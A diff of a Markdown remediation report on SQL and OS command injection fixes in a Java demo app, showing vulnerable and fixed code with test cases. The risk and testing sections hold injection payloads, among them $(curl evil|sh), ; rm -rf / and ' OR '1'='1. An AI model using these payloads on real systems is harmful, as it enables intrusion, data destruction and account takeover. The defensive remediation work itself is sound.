@@ -1,125 +1,113 @@
 # Security Vulnerability Fixes Applied
 
 ## Summary
-Fixed 3 critical security vulnerabilities identified in the Java security assessment:
+This run fixed the top 3 CRITICAL issues from `security-summary.json`:
 
-- **SQL Injection** in AuthService.authenticate (CWE-89)
-- **Command Injection** in CommandService.executeCommand (CWE-78) 
-- **Insecure Deserialization** in SerializationService.deserialize (CWE-502)
+| # | Issue | CWE | File |
+|---|-------|-----|------|
+| 1 | SQL Injection in `AuthService.resetPassword` (reachable unauthenticated via `UserController.handlePasswordReset`) | CWE-89 | `src/main/java/com/example/service/AuthService.java` |
+| 2 | SQL Injection in `UserRepository` (`findById`, `searchByName`, `deleteUser`, `findAllSorted`) | CWE-89 | `src/main/java/com/example/repository/UserRepository.java` |
+| 3 | OS Command Injection via `/bin/sh -c` in `CommandService.runShellCommand` | CWE-78 | `src/main/java/com/example/service/CommandService.java` |
+
+The changed files compile with `javac --release 11`.
 
 ## Detailed Fixes
 
-### 1. SQL Injection in AuthService.authenticate
-**File:** `src/main/java/com/example/service/AuthService.java:19`
-**Vulnerability:** String concatenation in SQL query allowing authentication bypass
-**Fix Applied:**
-- Replaced string concatenation with PreparedStatement
-- Used parameterized queries with `?` placeholders
-- Added `stmt.setString()` calls to safely bind parameters
+### 1. SQL Injection in AuthService.resetPassword
+**Risk:** The unauthenticated `token` and `password` request parameters were concatenated into an `UPDATE`. A token of `' OR '1'='1` reset every user's password, which meant full account takeover.
 
 **Before:**
 ```java
-String query = "SELECT * FROM users WHERE username = '" + username + 
-              "' AND password = '" + password + "'";
+String query = "UPDATE users SET password = '" + newPassword +
+              "' WHERE reset_token = '" + token + "'";
 Statement stmt = conn.createStatement();
+stmt.executeUpdate(query);
 ```
 
 **After:**
 ```java
-String query = "SELECT * FROM users WHERE username = ? AND password = ?";
-PreparedStatement stmt = conn.prepareStatement(query);
-stmt.setString(1, username);
-stmt.setString(2, password);
-```
-
-### 2. Command Injection in CommandService.executeCommand  
-**File:** `src/main/java/com/example/service/CommandService.java:9`
-**Vulnerability:** Direct execution of user input via Runtime.exec() enabling RCE
-**Fix Applied:**
-- Added input validation and command whitelisting
-- Replaced Runtime.exec() with ProcessBuilder for safer execution  
-- Implemented whitelist of allowed commands: ls, pwd, whoami, date
-- Added SecurityException for unauthorized commands
-
-**Before:**
-```java
-Process process = Runtime.getRuntime().exec(command);
-```
-
-**After:**
-```java
-// Validate and whitelist commands
-String[] allowedCommands = {"ls", "pwd", "whoami", "date"};
-String baseCommand = command.trim().split("\\s+")[0];
-// ... validation logic ...
-ProcessBuilder pb = new ProcessBuilder(command.trim().split("\\s+"));
-Process process = pb.start();
-```
-
-### 3. Insecure Deserialization in SerializationService
-**File:** `src/main/java/com/example/service/SerializationService.java:9`  
-**Vulnerability:** Unrestricted deserialization of untrusted data enabling RCE
-**Fix Applied:**
-- Created custom ValidatingObjectInputStream class
-- Implemented class type validation using whitelist
-- Added ALLOWED_CLASSES set with safe classes only
-- Updated deserializeFromBase64() to use secure deserialization
-
-**Before:**
-```java
-ObjectInputStream ois = new ObjectInputStream(bis);
-return ois.readObject();
-```
-
-**After:**
-```java
-ValidatingObjectInputStream ois = new ValidatingObjectInputStream(bis);
-return ois.readObject();
-
-// Custom class that validates types during deserialization
-private class ValidatingObjectInputStream extends ObjectInputStream {
-    protected Class<?> resolveClass(ObjectStreamClass desc) throws IOException, ClassNotFoundException {
-        String className = desc.getName();
-        if (!ALLOWED_CLASSES.contains(className)) {
-            throw new SecurityException("Deserialization of class not allowed: " + className);
-        }
-        return super.resolveClass(desc);
-    }
+if (token == null || token.trim().isEmpty() || newPassword == null) {
+    return;
+}
+try (Connection conn = getConnection();
+     PreparedStatement stmt = conn.prepareStatement(
+         "UPDATE users SET password = ? WHERE reset_token = ?")) {
+    stmt.setString(1, newPassword);
+    stmt.setString(2, token);
+    stmt.executeUpdate();
 }
 ```
+- Both values are now bound parameters.
+- A missing or blank token is ignored, so it can never match rows with an empty `reset_token`. The method returns silently to keep its existing no-exception contract.
+- The connection and statement are now closed with try-with-resources.
 
-## Security Impact
+### 2. SQL Injection in UserRepository (4 methods)
+**Risk:** Attackers could read any row, including the password column, through UNION payloads. `deleteUser` (unquoted numeric context, `1 OR 1=1`) could wipe the table. `ORDER BY` injection allowed blind data extraction.
 
-### Before Fixes:
-- **CRITICAL**: Attackers could bypass authentication with SQL injection
-- **CRITICAL**: Attackers could execute arbitrary system commands  
-- **CRITICAL**: Attackers could execute arbitrary code via malicious serialized objects
+**Before (representative):**
+```java
+String query = "SELECT * FROM users WHERE id = '" + userId + "'";
+Statement stmt = connection.createStatement();
+ResultSet rs = stmt.executeQuery(query);
+...
+String query = "SELECT * FROM users ORDER BY " + sortColumn;
+```
 
-### After Fixes:
-- ✅ SQL injection prevented by parameterized queries
-- ✅ Command injection prevented by whitelisting and ProcessBuilder
-- ✅ Insecure deserialization prevented by type validation
+**After:**
+```java
+// findById / deleteUser
+PreparedStatement stmt = connection.prepareStatement("SELECT * FROM users WHERE id = ?");
+stmt.setString(1, userId);
+
+// searchByName
+PreparedStatement stmt = connection.prepareStatement("SELECT * FROM users WHERE name LIKE ?");
+stmt.setString(1, "%" + name + "%");
+
+// findAllSorted - identifiers can't be bound, so use an allow-list
+private static final Set<String> SORTABLE_COLUMNS = Set.of("id", "name", "email");
+if (sortColumn == null || !SORTABLE_COLUMNS.contains(sortColumn)) {
+    throw new IllegalArgumentException("Invalid sort column: " + sortColumn);
+}
+```
+- `findById`, `searchByName` and `deleteUser` use `PreparedStatement` with bound parameters.
+- `findAllSorted` accepts only `id`, `name` or `email` and rejects anything else with `IllegalArgumentException`.
+- Statements and result sets now use try-with-resources so they no longer leak.
+
+### 3. OS Command Injection in CommandService.runShellCommand
+**Risk:** User input was passed to `/bin/sh -c "echo " + input`. Input such as `; rm -rf /` or `$(curl evil|sh)` gave remote code execution.
+
+**Before:**
+```java
+String[] cmd = {"/bin/sh", "-c", "echo " + userInput};
+Process process = Runtime.getRuntime().exec(cmd);
+// ...read stdout...
+```
+
+**After:**
+```java
+if (userInput == null) {
+    return "\n";
+}
+return userInput + "\n";
+```
+- The method only echoed its input, so it now returns the text directly and starts no shell or process. Shell metacharacters stay as literal text.
+- Behavior difference: the shell used to collapse runs of whitespace and expand variables and globs. That no longer happens, which is intended.
 
 ## Testing Recommendations
+1. **resetPassword:** call it with `token = "' OR '1'='1"` and check that no rows are updated. Check that a valid token still updates only the matching user. Check that a null or blank token updates nothing.
+2. **UserRepository:**
+   - `findById("1' OR '1'='1")` should return `null`.
+   - `searchByName("x' UNION SELECT ...")` should return no rows and raise no SQL error.
+   - `deleteUser("1 OR 1=1")` should delete nothing.
+   - `findAllSorted("name")` should work.
+   - `findAllSorted("(SELECT password FROM users LIMIT 1)")` should throw `IllegalArgumentException`.
+3. **runShellCommand:** `runShellCommand("hello; touch /tmp/pwned")` should return the literal string plus a newline, and `/tmp/pwned` should not be created.
+4. Run `mvn compile` / `mvn test` in CI to confirm the build passes.
 
-1. **SQL Injection Tests:**
-   - Test authentication with malicious payloads: `' OR '1'='1`
-   - Verify PreparedStatement properly escapes parameters
-
-2. **Command Injection Tests:**  
-   - Test with command chaining: `ls; rm -rf /`
-   - Verify only whitelisted commands execute
-
-3. **Deserialization Tests:**
-   - Test with malicious serialized objects
-   - Verify SecurityException thrown for non-whitelisted classes
-
-## Additional Security Notes
-
-- These fixes address the top 3 critical vulnerabilities from the security assessment
-- Additional vulnerabilities remain in the codebase and should be addressed in future iterations
-- Regular security assessments and code reviews are recommended
-- Consider implementing additional security controls like input validation framework and logging security controls
-
----
-*Fixes applied on 2026-01-12 by Claude Code security assessment*
+## Remaining Work (not addressed in this run)
+- SQL Injection in `AuthService.createUser` and `AuthService.getUserRole`, and in `PaymentService.processPayment`
+- Insecure Deserialization in `SerializationService.receiveObject` and `loadObject`
+- Path Traversal in `FileService.writeFile`
+- XXE in `XmlService`
+- Argument Injection in `CommandService.pingHost` and `compressFile`
+- Hardcoded credentials (`AuthService`, `DatabaseConfig`) and weak crypto (`CryptoUtil`)
